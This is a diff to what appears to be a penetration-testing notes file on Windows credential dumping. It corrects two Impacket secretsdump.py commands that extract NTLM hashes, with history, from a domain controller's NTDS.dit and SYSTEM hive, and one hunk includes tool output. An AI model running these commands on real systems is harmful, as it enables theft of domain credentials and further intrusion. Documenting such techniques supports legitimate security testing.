@@ -112,7 +112,7 @@ Required files:
 - SYSTEM (`C:\Windows\System32\config\SYSTEM`)
 
 ```plain
-secretsdump.py -system SYSTEM -ntds NTDS.dit -hashes lmhash:nthash LOCAL -outputfile ntlm-extract -just-dc-ntlm -user-status -history
+secretsdump.py -system SYSTEM -ntds NTDS.dit LOCAL -outputfile ntlm-extract -just-dc-ntlm -user-status -history
 ```
 
 ### Dump SAM (local)
@@ -283,7 +283,7 @@ Required files:
 - SYSTEM (`C:\Windows\System32\config\SYSTEM`)
 
 ```plain
-$ secretsdump.py -system SYSTEM -ntds NTDS.dit -hashes lmhash:nthash LOCAL -outputfile ntlm-extract -just-dc-ntlm -user-status -history
+$ secretsdump.py -system SYSTEM -ntds NTDS.dit LOCAL -outputfile ntlm-extract -just-dc-ntlm -user-status -history
 Impacket v0.9.24.dev1+20210814.5640.358fc7c6 - Copyright 2021 SecureAuth Corporation
 
 [*] Target system bootKey: 0xa78f11b1234567893f2b6ea8613764
